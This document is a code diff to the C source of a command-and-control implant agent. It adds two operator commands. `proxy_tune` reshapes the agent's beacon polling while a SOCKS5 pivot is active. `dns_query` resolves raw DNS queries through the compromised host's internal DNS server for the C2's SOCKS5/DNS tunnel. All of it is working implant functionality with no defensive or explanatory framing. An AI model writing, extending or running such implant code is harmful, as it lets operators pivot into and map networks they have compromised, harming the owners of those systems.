@@ -19,6 +19,7 @@
 
 #include "agent_args.h"
 #include "agent_identity.h"
+#include "resolver.h"
 #include "stager_iface.h"
 
 #ifndef C2_AGENT_ENABLE_BOF
@@ -672,6 +673,12 @@ static int *g_need_checkin;
 /* Live config, so a C2 command can retune beaconing without reconnecting. */
 static c2_agent_config *g_runtime_cfg;
 
+/* Original profile saved by `!proxy_tune --mode on` and restored by
+ * `--mode off` when the SOCKS5 pivot stops. */
+static int g_pivot_tuned;
+static int32_t g_saved_poll_interval;
+static int32_t g_saved_poll_window;
+
 /* Parse a decimal profile value and enforce the same bounds the Go agent
  * uses. Returns 0 on success, -1 on malformed or out-of-range input. */
 static int parse_sleep_value(const char *text, long min, long max, long *out) {
@@ -725,6 +732,109 @@ static void run_set_sleep(const c2_str_list *cmd, obuf *out) {
     *g_need_checkin = 1;
   obuf_printf(out, "profile updated: interval=%lds jitter=%ld%%\n", interval,
               jitter);
+}
+
+/* `!proxy_tune --mode on --interval <s> --window <s>` temporarily retunes the
+ * poll profile while a SOCKS5 pivot is bound; `--mode off` restores the
+ * pre-pivot interval and window. */
+static void run_proxy_tune(const c2_str_list *cmd, obuf *out) {
+  if (g_runtime_cfg == NULL) {
+    obuf_append_lit(out, "proxy_tune: runtime config unavailable\n");
+    return;
+  }
+  char mode[16] = "";
+  c2_cmd_pick_flag(cmd, "--mode", mode, sizeof(mode));
+  if (strcmp(mode, "on") == 0) {
+    char interval_text[32] = "";
+    char window_text[32] = "";
+    c2_cmd_pick_flag(cmd, "--interval", interval_text, sizeof(interval_text));
+    c2_cmd_pick_flag(cmd, "--window", window_text, sizeof(window_text));
+    long interval = 0, window = 0;
+    if (parse_sleep_value(interval_text, 1, 86400, &interval) != 0 ||
+        parse_sleep_value(window_text, 1, 3600, &window) != 0) {
+      obuf_append_lit(out, "usage: proxy_tune --mode on --interval <1-86400> "
+                           "--window <1-3600>\n");
+      return;
+    }
+    if (!g_pivot_tuned) {
+      g_saved_poll_interval = g_runtime_cfg->poll_interval;
+      g_saved_poll_window = g_runtime_cfg->poll_window;
+      g_pivot_tuned = 1;
+    }
+    g_runtime_cfg->poll_interval = (int32_t)interval;
+    g_runtime_cfg->poll_window = (int32_t)window;
+    if (g_need_checkin != NULL)
+      *g_need_checkin = 1;
+    obuf_printf(out, "pivot profile active: interval=%lds window=%lds\n",
+                interval, window);
+    return;
+  }
+  if (strcmp(mode, "off") == 0) {
+    if (!g_pivot_tuned) {
+      obuf_append_lit(out, "proxy_tune: pivot profile not active\n");
+      return;
+    }
+    g_runtime_cfg->poll_interval = g_saved_poll_interval;
+    g_runtime_cfg->poll_window = g_saved_poll_window;
+    g_pivot_tuned = 0;
+    if (g_need_checkin != NULL)
+      *g_need_checkin = 1;
+    obuf_append_lit(out, "pivot profile restored\n");
+    return;
+  }
+  obuf_append_lit(out, "usage: proxy_tune --mode on|off\n");
+}
+
+/* `!dns_query --token <t> --query <base64> [--server host[:port]]`: resolve
+ * one raw DNS query for the C2 SOCKS5/DNS helper. A --server address is tried
+ * first over UDP so internal records and TTLs survive; otherwise (or on
+ * forwarding failure) the pluggable resolver handles A/AAAA locally. */
+static void run_dns_query(const c2_str_list *cmd, obuf *out) {
+  char token[128] = "";
+  char query_b64[8192] = "";
+  char server[256] = "";
+  c2_cmd_pick_flag(cmd, "--token", token, sizeof(token));
+  c2_cmd_pick_flag(cmd, "--query", query_b64, sizeof(query_b64));
+  c2_cmd_pick_flag(cmd, "--server", server, sizeof(server));
+  if (token[0] == '\0' || query_b64[0] == '\0') {
+    obuf_append_lit(out, "dns_query: --token and --query are required\n");
+    return;
+  }
+  uint8_t raw[4096];
+  size_t raw_len = 0;
+  if (c2_base64url_decode(query_b64, strlen(query_b64), raw, sizeof(raw),
+                          &raw_len) != C2_OK ||
+      raw_len <= 12 || raw_len > sizeof(raw)) {
+    obuf_append_lit(out, "dns_query: invalid base64 query\n");
+    return;
+  }
+
+  uint8_t *reply = (uint8_t *)malloc(65536u);
+  if (reply == NULL) {
+    obuf_append_lit(out, "dns_query: out of memory\n");
+    return;
+  }
+  size_t reply_len = 0;
+  int ok = 0;
+  if (server[0] != '\0' &&
+      c2_resolver_forward_udp(raw, raw_len, server, reply, 65536u, &reply_len,
+                              10000) == 0) {
+    ok = 1;
+  } else {
+    c2_resolver_config cfg;
+    memset(&cfg, 0, sizeof(cfg));
+    if (g_runtime_cfg != NULL) {
+      cfg.doh_server = &g_runtime_cfg->doh_server;
+      cfg.ca_pem = &g_runtime_cfg->ca_pem;
+    }
+    if (c2_resolver_query(&cfg, raw, raw_len, reply, 65536u, &reply_len) == 0)
+      ok = 1;
+  }
+  if (ok && reply_len > 0)
+    obuf_append(out, (const char *)reply, reply_len);
+  else
+    obuf_append_lit(out, "dns_query: resolution failed\n");
+  free(reply);
 }
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
@@ -1092,6 +1202,10 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
     run_stat(&m->cmd_slice, out);
   } else if (cmd_eq(name, "set_sleep")) {
     run_set_sleep(&m->cmd_slice, out);
+  } else if (cmd_eq(name, "proxy_tune")) {
+    run_proxy_tune(&m->cmd_slice, out);
+  } else if (cmd_eq(name, "dns_query")) {
+    run_dns_query(&m->cmd_slice, out);
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
   } else if (cmd_eq(name, "proxy_start")) {
     run_proxy_start(s, mem, &m->cmd_slice, out);
